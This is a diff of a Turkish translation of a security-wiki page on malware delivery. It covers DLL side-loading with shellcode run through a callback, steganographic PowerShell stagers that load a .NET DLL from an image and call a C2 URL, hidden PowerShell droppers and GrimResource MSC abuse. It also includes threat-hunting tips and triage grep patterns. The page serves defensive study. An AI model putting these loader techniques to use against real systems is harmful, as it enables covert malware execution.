-CPL daha sonra:
-- `C:\Windows\Tasks\editor.dat` konumundaki bir **AES-256-CBC** blob’unu okur
-- **Windows CNG / `bcrypt.dll`** aracılığıyla şifresini çözer
-- Çalıştırılabilir bellek ayırır ve çözülen shellcode’u buraya kopyalar
-- Shellcode pointer’ını **`EnumUILanguagesW`** için callback olarak ileterek onu dolaylı biçimde çalıştırır
+CPL daha sonra şunları yapar:
+- `C:\Windows\Tasks\editor.dat` konumundan bir **AES-256-CBC** blob'u okur
+- Bunu **Windows CNG / `bcrypt.dll`** aracılığıyla çözer
+- Yürütülebilir bellek ayırır ve şifre çözülmüş kabuk kodunu kopyalar
+- Kabuk kodu işaretçisini **`EnumUILanguagesW`** için geri çağırım işlevi olarak vererek dolaylı biçimde yürütür
 
-Son adım ayrıca araştırılmaya değer: malware, yürütmeyi devretmek için çoğu zaman doğrudan `((void(*)())buf)()` atlamasından kaçınır ve bunun yerine **callback alan meşru bir WinAPI** işlevini kötüye kullanır.
+Bu son adım ayrıca avlanmaya değer: kötü amaçlı yazılımlar genellikle doğrudan bir `((void(*)())buf)()` sıçramasından kaçınır ve bunun yerine yürütmeyi devretmek için **meşru, geri çağırım alan bir WinAPI** 'yi kötüye kullanır.
 
-Bu kampanyadaki çözülen payload, son PE’yi tamamen belleğe eşleyen ve yürütmeyi devretmeden önce mevcut process içinde **AMSI/WLDP/ETW**’yi patch’leyen **Donut** shellcode’uydu. Side-loading ve bellekte kalan post-processing hakkında daha ayrıntılı notlar için:
+Bu kampanyadaki şifresi çözülmüş yük, **Donut** kabuk koduydu; bu kod daha sonra son PE'yi tamamen belleğe eşledi ve yürütmeyi devretmeden önce geçerli işlemde **AMSI/WLDP/ETW** yamaladı. Yan yükleme ve bellekte kalan son işleme hakkında daha ayrıntılı notlar için:
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/dll-hijacking/README.md
@@ -302,30 +302,30 @@ Bu kampanyadaki çözülen payload, son PE’yi tamamen belleğe eşleyen ve yü
 ../../windows-hardening/av-bypass.md
 {{#endref}}
 
-Pratik inceleme ipuçları:
-- Ardından görünür bir decoy belgesi açan `.lnk` dosyasının `powershell.exe` veya `conhost.exe` başlatması.
-- **`C:\Users\Public\`** konumuna kısa süreli indirmeler yapılmasının ardından dosyaların anlamsız uzantılardan hemen yeniden adlandırılması.
-- `GoogleErrorReport` gibi sıradan adlara sahip zamanlanmış görevlerin **kullanıcının yazabildiği dizinlerden** çalıştırılması.
-- Güvenilir binary’lerin aynı sistem dışı dizindeki **`.cpl` / `.dll`** dosyalarını yüklemesi.
-- **`C:\Windows\Tasks\`** altına Base64 metin blob’ları yazılması ve bunların ardından side-load edilmiş modül tarafından okunması.
+Pratik avlanma noktaları:
+- `.lnk` dosyasının `powershell.exe` veya `conhost.exe` başlatmasının ardından ekranda görünen bir sahte belge.
+- **`C:\Users\Public\`** konumuna kısa süreli indirmelerin ardından anlamsız uzantılardan hemen yeniden adlandırma.
+- **Kullanıcı tarafından yazılabilir dizinlerden** çalışan ve `GoogleErrorReport` gibi sıradan adlara sahip zamanlanmış görevler.
+- Aynı sistem dışı dizinden **`.cpl` / `.dll`** dosyalarını yükleyen güvenilir ikililer.
+- **`C:\Windows\Tasks\`** altına yazılan ve ardından yan yüklenmiş modül tarafından okunan Base64 metin blob'ları.
 
-## Görüntülerde steganografiyle sınırlandırılmış payload’lar (PowerShell stager)
+## <span class="translation-source-anchor" id="steganography-delimited-payloads-in-images-powershell-stager"></span>Görüntülere yerleştirilmiş, steganografi sınırlayıcılarıyla ayrılmış yükler (PowerShell hazırlayıcısı)
 
-Güncel loader zincirleri, Base64 PowerShell stager’ını çözüp çalıştıran, obfuscate edilmiş JavaScript/VBS gönderir. Bu stager, düz metin olarak benzersiz başlangıç/bitiş işaretleyicileri arasına gizlenmiş Base64 kodlu bir .NET DLL içeren görüntüyü (çoğunlukla GIF) indirir. Script bu ayraçları arar (gerçek saldırılarda görülen örnekler: «<<sudo_png>> … <<sudo_odt>>>»), aradaki metni çıkarır, byte’lara Base64 decode eder, assembly’yi belleğe yükler ve bilinen bir giriş metodunu C2 URL’siyle çağırır.<sup>[[5]](#references)</sup>
+Yakın tarihli yükleyici zincirleri, kodu çözüp Base64 PowerShell hazırlayıcısını çalıştıran, gizlenmiş bir JavaScript/VBS sunar. Bu hazırlayıcı, benzersiz başlangıç/bitiş işaretleyicileri arasında düz metin olarak gizlenmiş Base64 kodlu bir .NET DLL içeren bir görüntü (genellikle GIF) indirir. Betik bu sınırlayıcıları arar (sahada görülen örnekler: «<<sudo_png>> … <<sudo_odt>>>»), aradaki metni çıkarır, Base64 kodunu baytlara çözer, derlemeyi belleğe yükler ve bilinen bir giriş yöntemini C2 URL’siyle çağırır.<sup>[[5]](#references)</sup>
 
-İş Akışı
-- Aşama 1: Arşivlenmiş JS/VBS dropper → gömülü Base64’ü çözer → `-nop -w hidden -ep bypass` parametreleriyle PowerShell stager’ını başlatır.
-- Aşama 2: PowerShell stager’ı → görüntüyü indirir, işaretleyicilerle sınırlandırılmış Base64’ü çıkarır, .NET DLL’ini belleğe yükler ve metodunu (ör. VAI) C2 URL’si ile seçenekleri ileterek çağırır.
-- Aşama 3: Loader son payload’ı alır ve genellikle process hollowing yoluyla güvenilir bir binary’ye (yaygın olarak MSBuild.exe) inject eder.<sup>[[7]](#references)[[8]](#references)</sup> Process hollowing ve güvenilir yardımcı program proxy execution hakkında daha fazla bilgi için:
+İş akışı
+- Aşama 1: Arşivlenmiş JS/VBS indiricisi → gömülü Base64 kodunu çözer → -nop -w hidden -ep bypass ile PowerShell hazırlayıcısını başlatır.
+- Aşama 2: PowerShell hazırlayıcısı → görüntüyü indirir, işaretçilerle sınırlandırılmış Base64 kodunu ayıklar, .NET DLL’sini belleğe yükler ve yöntemini (ör. VAI) C2 URL’sini ve seçenekleri ileterek çağırır.
+- Aşama 3: Yükleyici son yükü alır ve genellikle güvenilir bir ikili dosyanın (çoğunlukla MSBuild.exe) içine süreç boşaltma yoluyla enjekte eder.<sup>[[7]](#references)[[8]](#references)</sup> Süreç boşaltma ve güvenilir yardımcı programları vekil olarak kullanarak kod yürütme hakkında daha fazla bilgiye buradan ulaşabilirsiniz:
 
 {{#ref}}
 ../../reversing/common-api-used-in-malware.md
 {{#endref}}
 
-Bir görüntüden DLL’i çıkarıp bellekteki .NET metodunu çağırmaya yönelik PowerShell örneği:
+Bir görüntüden DLL ayıklamak ve .NET yöntemini bellekte çağırmak için PowerShell örneği:
 
 <details>
-<summary>PowerShell stego payload extractor and loader</summary>
+<summary>PowerShell steganografik yük çıkarıcısı ve yükleyicisi</summary>
 
 ```powershell
 # Download the carrier image and extract a Base64 DLL between custom markers, then load and invoke it in-memory
@@ -352,35 +352,35 @@ $null = $method.Invoke($null, @($C2, $env:PROCESSOR_ARCHITECTURE))
 </details>
 
 Notlar
-- Bu, ATT&CK T1027.003'tür (steganografi/işaretçi gizleme).<sup>[[6]](#references)</sup> İşaretçiler kampanyalara göre değişir.
-- AMSI/ETW bypass ve string obfuscation, assembly yüklenmeden önce yaygın olarak uygulanır.
-- Tehdit avı: İndirilen görselleri bilinen ayraçlar için tarayın; görsellere erişip hemen Base64 blob'larını decode eden PowerShell'i belirleyin.
+- Bu, ATT&CK T1027.003’tür (steganografi/işaretçi gizleme).<sup>[[6]](#references)</sup> İşaretçiler kampanyalara göre değişir.
+- Derleme yüklenmeden önce genellikle AMSI/ETW atlatma ve dizelerin gizliliğini kaldırma işlemleri uygulanır.
+- Avcılık: İndirilen görüntülerde bilinen sınırlayıcıları tarayın; görüntülere erişip hemen ardından Base64 bloklarının kodunu çözen PowerShell süreçlerini belirleyin.
 
-Ayrıca stego araçlarına ve carving tekniklerine bakın:
+Ayrıca stego araçlarına ve ayıklama tekniklerine bakın:
 
 {{#ref}}
 ../../stego/workflow/README.md#quick-triage-checklist-first-10-minutes
 {{#endref}}
 
-## JS/VBS droppers → Base64 PowerShell staging
+## <span class="translation-source-anchor" id="jsvbs-droppers--base64-powershell-staging"></span>JS/VBS indiricileri → Base64 PowerShell hazırlığı
 
-Yinelenen bir ilk aşama, bir arşiv içinde gönderilen, küçük ve yoğun şekilde obfuscate edilmiş bir `.js` veya `.vbs` dosyasıdır. Tek amacı, gömülü bir Base64 string'ini decode etmek ve HTTPS üzerinden sonraki aşamayı başlatmak için PowerShell'i `-nop -w hidden -ep bypass` ile çalıştırmaktır.<sup>[[5]](#references)</sup>
+Tekrarlanan bir ilk aşamada, bir arşiv içinde teslim edilen küçük ve yoğun biçimde gizlenmiş bir `.js` veya `.vbs` dosyası bulunur. Tek amacı, gömülü bir Base64 dizgesini çözmek ve sonraki aşamayı HTTPS üzerinden başlatmak üzere `-nop -w hidden -ep bypass` parametreleriyle PowerShell’i çalıştırmaktır.<sup>[[5]](#references)</sup>
 
-İskelet mantık (soyut):
-- Kendi dosya içeriğini oku
-- Gereksiz string'ler arasındaki Base64 blob'unu bul
-- ASCII PowerShell'e decode et
-- `wscript.exe`/`cscript.exe` kullanarak `powershell.exe` çalıştır
+İskelet mantığı (soyut):
+- Kendi dosyasının içeriğini oku
+- Önemsiz dizeler arasındaki Base64 bloğunu bul
+- ASCII PowerShell’e çöz
+- `wscript.exe`/`cscript.exe` kullanarak `powershell.exe` çağrısıyla çalıştır
 
-Tehdit avı ipuçları
-- Komut satırında `-enc`/`FromBase64String` içeren `powershell.exe` süreçlerini başlatan, arşivlenmiş JS/VBS ekleri.
-- Kullanıcı temp dizinlerinden `powershell.exe -nop -w hidden` başlatan `wscript.exe`.
+Avlanma ipuçları
+- Komut satırında `powershell.exe` ile `-enc`/`FromBase64String` çalıştıran arşivlenmiş JS/VBS ekleri.
+- Kullanıcı geçici dizin yollarından `wscript.exe` tarafından başlatılan `powershell.exe -nop -w hidden`.
 
-## MSC belgeleri yürütme kapsayıcıları olarak (GrimResource)
+## <span class="translation-source-anchor" id="msc-documents-as-execution-containers-grimresource"></span>Yürütme kapsayıcıları olarak MSC belgeleri (GrimResource)
 
-Microsoft Management Console dosyaları (`.msc`), normalde `mmc.exe` tarafından açılan XML konsol tanımlarıdır. **GrimResource**, eski bir XSS primitive'i içeren `apds.dll` kaynağına yönelik bir `StringTable` referansını silahlandırır; böylece kullanıcının hazırlanmış konsolu açması, JavaScript'in `mmc.exe` içinde çalışmasına neden olur. Gözlemlenen örneklerde, olağan Office-macro yolunu kullanmadan bir .NET payload'ı başlatmak için `transformNode` tabanlı obfuscation, **DotNetToJScript** ile birleştirilmiştir.<sup>[[9]](#references)</sup>
+Microsoft Yönetim Konsolu dosyaları (`.msc`), normalde `mmc.exe` tarafından açılan XML konsol tanımlarıdır. **GrimResource** , eski bir XSS ilkelini içeren `StringTable` kaynağına yönelik bir `apds.dll` başvurusunu kötüye kullanır; böylece kullanıcı hazırlanmış konsolu açtığında JavaScript `mmc.exe` içinde çalışır. Gözlemlenen örnekler, olağan Office makrosu yolunu kullanmadan bir .NET yükünü başlatmak için `transformNode` tabanlı gizlemeyi **DotNetToJScript** ile birleştiriyordu.<sup>[[9]](#references)</sup>
 
-Statik ilk inceleme için güvenilmeyen bir MSC'yi metin olarak ele alın ve üzerine **çift tıklamayın**:<sup>[[9]](#references)</sup>
+Statik ilk inceleme için güvenilmeyen bir MSC dosyasını metin olarak ele alın ve dosyaya **çift tıklamayın** :<sup>[[9]](#references)</sup>
 
 ```bash
 file lure.msc
@@ -389,13 +389,13 @@ grep -Eina 'apds\.dll|res://|StringTable|transformNode|ActiveXObject|FromBase64S
 strings -el lure.msc | grep -Ei 'powershell|cmd\.exe|http|base64'
 ```
 
-Yüksek sinyalli runtime pivotları arasında `mmc.exe`’nin CLR veya script bileşenlerini yüklemesi, ağ bağlantıları kurması ya da `powershell.exe`, `cmd.exe`, `wscript.exe`, `cscript.exe`, `mshta.exe`, `rundll32.exe` veya beklenmeyen bir executable başlatması yer alır. Format meşru olduğundan, tespitler her MSC’yi engellemek yerine **kaynak + şüpheli XML/script içeriği + `mmc.exe` davranışı** ilişkisini kurmalıdır.<sup>[[9]](#references)</sup>
+Yüksek sinyalli çalışma zamanı göstergeleri; `mmc.exe`'nin CLR'ı veya betik bileşenlerini yüklemesi, ağ bağlantıları kurması ya da `powershell.exe`, `cmd.exe`, `wscript.exe`, `cscript.exe`, `mshta.exe`, `rundll32.exe` veya beklenmeyen bir yürütülebilir dosya başlatmasıdır. Biçim meşru olduğundan, tespitler her MSC dosyasını engellemek yerine **kaynağı + şüpheli XML/betik içeriğini + `mmc.exe` davranışını** ilişkilendirmelidir.<sup>[[9]](#references)</sup>
 
-## PDF/QR yönlendiricileri ve payload gating
+## <span class="translation-source-anchor" id="pdfqr-redirectors-and-payload-gating"></span>PDF/QR yönlendirmeleri ve yükün koşullu sunulması
 
-Bir PDF’nin işe yaraması için exploit içermesi gerekmez. Güncel kampanyalarda zararsız görünen bir belgeye **QR code veya sıradan bir bağlantı** yerleştirilir, tarayıcı oturumu e-posta kontrollerinin dışına yönlendirilir ve hedef, alıcının adresine göre kişiselleştirilir. Microsoft, QR URL’leri alıcıya özel olan ve RaccoonO365 kimlik bilgisi toplama altyapısına yönlendiren 2025 tarihli PDF’leri belgeledi; paralel bir zincirde ise IP/ortam gating kullanılarak seçili ziyaretçilere JavaScript/MSI yolu, tarayıcılara veya izin verilmeyen istemcilere ise zararsız bir PDF sunuldu.<sup>[[10]](#references)</sup>
+Bir PDF'nin işe yaraması için istismar içermesi gerekmez. Yakın tarihli kampanyalar, zararsız görünen bir belgeye **QR kodu veya sıradan bir bağlantı** yerleştiriyor, tarayıcı oturumunu e-posta denetimlerinden uzaklaştırıyor ve hedefi alıcının adresine göre kişiselleştiriyor. Microsoft, QR URL'leri alıcıya özel olan ve RaccoonO365 kimlik bilgisi toplama altyapısına yönlendiren 2025 tarihli PDF'leri belgeledi; paralel bir zincir, IP/ortam koşullarına göre seçili ziyaretçilere JavaScript/MSI yolu sunarken tarayıcılara veya izin verilmeyen istemcilere zararsız bir PDF döndürüyordu.<sup>[[10]](#references)</sup>
 
-Hem PDF eylemlerini hem de oluşturulan QR code’ları triage edin. Bir QR, çıkarılabilir görüntü olarak saklanmak yerine vektör olarak çizilmiş olabilir; bu nedenle gömülü görüntüleri çıkarmanın yanı sıra her sayfayı rasterleştirin:
+PDF'deki her iki eylemi de ve oluşturulan QR kodlarını inceleyin. QR kodu, dışa aktarılabilir bir görüntü olarak saklanmak yerine vektörlerle çizilmiş olabilir; bu nedenle gömülü görüntüleri çıkarmanın yanı sıra her sayfayı da rasterleştirin:
 
 ```bash
 pdfid.py lure.pdf
@@ -407,11 +407,11 @@ pdftoppm -png -r 300 lure.pdf page
 zbarimg --quiet image-*.png page-*.png
 ```
 
-Yalıtılmış bir analiz sisteminden kimlik doğrulaması yapmadan çözülmüş hedefleri ve yönlendirmeleri inceleyin. Araştırmada işe yarayan özellikler arasında gövdesi neredeyse boş e-postalarla gönderilen, yalnızca QR kodu içeren PDF’ler; sorgu parametresine gömülü alıcı e-posta adresi; saygın barındırma hizmetleri üzerinden yapılan birden fazla yönlendirme ve IP’ye, coğrafi konuma, çerezlere, yönlendiren sayfaya veya user agent’a göre döndürülen farklı içerikler bulunur. Tek bir sandbox isteği yalnızca yem içeriği alabileceğinden, istekleri kontrollü profillerle karşılaştırın.<sup>[[10]](#references)</sup>
+Kodunu çözülmüş hedefleri ve yönlendirmeleri, kimlik doğrulaması yapmadan, yalıtılmış bir analiz sisteminden inceleyin. Avlanma için yararlı özellikler arasında gövdesi neredeyse boş e-postalarda yalnızca QR kodu içeren PDF'ler, sorgu parametresine eklenmiş alıcı e-posta adresi, saygın barındırma hizmetleri üzerinden gerçekleşen birden fazla yönlendirme ve IP, coğrafi konum, çerezler, yönlendiren sayfa veya kullanıcı aracısına göre döndürülen farklı içerikler bulunur. Tek bir sanal alan isteği yalnızca yem içeriği alabileceğinden, istekleri kontrollü profillerle karşılaştırın.<sup>[[10]](#references)</sup>
 
-## NTLM hash'lerini çalmak için Windows dosyaları
+## <span class="translation-source-anchor" id="windows-files-to-steal-ntlm-hashes"></span>NTLM karmalarını çalmak için kullanılan Windows dosyaları
 
-**NTLM kimlik bilgilerini çalınabilecek yerler** hakkındaki sayfaya bakın:
+**NTLM kimlik bilgilerini çalmak için kullanılan yerler** hakkındaki sayfaya göz atın:
 
 {{#ref}}
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
@@ -422,20 +422,20 @@ Yalıtılmış bir analiz sisteminden kimlik doğrulaması yapmadan çözülmü�
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [HTB Job – LibreOffice macro → IIS webshell → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
-- [2] [Check Point Research – ZipLine Campaign: ABD şirketlerini hedef alan gelişmiş bir phishing saldırısı](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
-- [3] [Rapid7 – Malware à la Mode: Çin temalı bir loader zinciri üzerinden Dropping Elephant’ın taktiklerini izleme](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
-- [4] [Hijack the TypeLib – Yeni COM persistence tekniği (CICADA8)](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
-- [5] [Unit 42 – PhantomVAI Loader çeşitli infostealer'lar yayıyor](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
-- [6] [MITRE ATT&CK – Steganography (T1027.003)](https://attack.mitre.org/techniques/T1027/003/)
-- [7] [MITRE ATT&CK – Process Hollowing (T1055.012)](https://attack.mitre.org/techniques/T1055/012/)
-- [8] [MITRE ATT&CK – Güvenilir geliştirici yardımcı programları proxy execution: MSBuild (T1127.001)](https://attack.mitre.org/techniques/T1127/001/)
-- [9] [Elastic Security Labs – GrimResource: İlk erişim ve kaçınma için Microsoft Management Console](https://www.elastic.co/security-labs/threat-command/grimresource)
-- [10] [Microsoft Security Blog – Tehdit aktörleri vergi sezonunu kullanarak vergi temalı phishing kampanyaları yürütüyor](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
-- [11] [Cisco Talos – UAT-11587 teslimat zinciri ve Antino backdoor'u](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
+- [1] [HTB Job – LibreOffice makrosu → IIS web kabuğu → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
+- [2] [Check Point Research – ZipLine Kampanyası: ABD Şirketlerini Hedef Alan Gelişmiş Bir Kimlik Avı Saldırısı](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
+- [3] [Rapid7 – Moda Gibi Kötü Amaçlı Yazılım: Çin temalı bir yükleyici zinciri üzerinden Dropping Elephant'ın taktiklerinin izlenmesi](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
+- [4] [TypeLib'i Ele Geçirme – Yeni COM kalıcılık tekniği (CICADA8)](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
+- [5] [Unit 42 – PhantomVAI Yükleyicisi Çeşitli Bilgi Hırsızlarını Dağıtıyor](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
+- [6] [MITRE ATT&CK – Steganografi (T1027.003)](https://attack.mitre.org/techniques/T1027/003/)
+- [7] [MITRE ATT&CK – Süreç Boşaltma (T1055.012)](https://attack.mitre.org/techniques/T1055/012/)
+- [8] [MITRE ATT&CK – Güvenilir Geliştirici Yardımcı Programlarıyla Ara Sunucu Üzerinden Yürütme: MSBuild (T1127.001)](https://attack.mitre.org/techniques/T1127/001/)
+- [9] [Elastic Security Labs – GrimResource: İlk erişim ve kaçınma için Microsoft Yönetim Konsolu](https://www.elastic.co/security-labs/threat-command/grimresource)
+- [10] [Microsoft Security Blog – Tehdit aktörleri, vergi temalı kimlik avı kampanyaları düzenlemek için vergi döneminden yararlanıyor](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
+- [11] [Cisco Talos – UAT-11587 teslimat zinciri ve Antino arka kapısı](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
 - [12] [FortiGuard Labs - BITTER, PapRAT ile cephaneliğini genişletiyor](https://www.fortinet.com/blog/threat-research/bitter-expands-its-arsenal-with-paprat)
 - [13] [Microsoft Learn - ftp komutu](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/ftp)
 - [14] [LOLBAS - Ftp.exe](https://lolbas-project.github.io/lolbas/Binaries/Ftp/)
-- [15] [Microsoft Learn - Custom Action Type 2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
-- [16] [Microsoft Learn - Custom Action dönüş işleme seçenekleri](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
+- [15] [Microsoft Learn - Özel Eylem Türü 2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
+- [16] [Microsoft Learn - Özel Eylem Dönüş İşleme Seçenekleri](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
 {{#include ../../banners/hacktricks-training.md}}
